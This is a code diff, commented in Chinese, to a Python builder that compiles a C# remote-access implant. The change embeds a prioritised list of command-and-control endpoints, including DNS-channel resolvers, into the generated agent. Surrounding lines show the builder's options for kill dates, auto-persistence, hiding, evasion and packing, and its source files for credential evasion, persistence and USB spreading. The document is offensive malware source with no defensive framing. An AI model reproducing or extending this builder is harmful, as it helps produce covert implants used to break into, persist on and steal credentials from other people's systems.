@@ -68,6 +68,12 @@ namespace Yj
         public const bool AutoOps = %(auto_ops)s;
         public const string AutoOpsLevel = %(auto_ops_level)s;
         public const string Ver = %(ver)s;
+        // F2 内嵌端点表：字段顺序固定（与 YjEndpoints.cs 对齐）：
+        // id, priority, transport, mode, host, port, uri_poll, user_agent,
+        // dns_domain, resolver, resolver_port
+        public static readonly string[][] Endpoints = new string[][] {
+            %(endpoints)s
+        };
     }
 }
 '''
@@ -106,6 +112,27 @@ def _pick_server_pub(server, spec_dict):
     if len(pub) != 32:
         raise RuntimeError("server_pub_b64 解出 %d 字节，X25519 公钥必须 32 字节" % len(pub))
     return pub_override, pub
+
+
+def _cs_endpoints(endpoints):
+    """把 BuildSpec 的规范化端点列表渲染成 C# 字符串数组行。"""
+    rows = []
+    for ep in endpoints or []:
+        vals = [
+            str(ep.get("id", "")),
+            str(int(ep.get("priority", 0) or 0)),
+            str(ep.get("transport", "tcp")),
+            str(ep.get("mode", "session")),
+            str(ep.get("host", "")),
+            str(int(ep.get("port", 0) or 0)),
+            str(ep.get("uri_poll", "/api/v1/status")),
+            str(ep.get("user_agent", "")),
+            str(ep.get("dns_domain", "")),
+            str(ep.get("resolver", "")),
+            str(int(ep.get("resolver_port", 0) or 0)),
+        ]
+        rows.append("new string[] { " + ", ".join(_q(v) for v in vals) + " }")
+    return ",\n            ".join(rows)
 
 
 def _resolve_p256_pub(server, spec_dict, pub_override):
@@ -165,7 +192,7 @@ def build_cs(server, spec_dict, spec_obj=None):
                      "uri_poll", "uri_result", "user_agent", "kill_date", "debug",
                      "build_token", "autopersist", "autohide", "persist_method",
                      "icon", "console", "evasion", "evasion_strict", "pack",
-                     "auto_ops", "auto_ops_level")})
+                     "auto_ops", "auto_ops_level", "endpoints")})
 
     p256_pub = _resolve_p256_pub(server, spec_dict, pub_override)
 
@@ -199,6 +226,7 @@ def build_cs(server, spec_dict, spec_obj=None):
         "auto_ops": "true" if spec.auto_ops else "false",
         "auto_ops_level": _q(spec.auto_ops_level),
         "ver": _q("%s-cs" % __version__),
+        "endpoints": _cs_endpoints(getattr(spec, "endpoints", [])),
     }
 
     tmp = tempfile.mkdtemp(prefix="yjcs_")
@@ -229,7 +257,11 @@ def build_cs(server, spec_dict, spec_obj=None):
             os.path.join(CS_DIR, "YjEvasionMemoryPart2.cs"),
             os.path.join(CS_DIR, "YjEvasionDeepPart2.cs"),
             os.path.join(CS_DIR, "YjEvasionCredPart2.cs"),
-            os.path.join(CS_DIR, "YjAgent.cs")] + [
+            os.path.join(CS_DIR, "YjAgent.cs"),
+            os.path.join(CS_DIR, "YjRhythm.cs"),
+            os.path.join(CS_DIR, "YjEndpoints.cs"),
+            os.path.join(CS_DIR, "YjJson.cs"),
+            os.path.join(CS_DIR, "YjAgentRuntime.cs")] + [
             os.path.join(CS_DIR, n) for n in (
                 "YjTransport.cs", "YjUtil.cs", "YjAgentIo.cs", "YjProgram.cs",
                 "YjExecutorCore.cs", "YjExecutorPersist.cs", "YjExecutorUsb.cs",
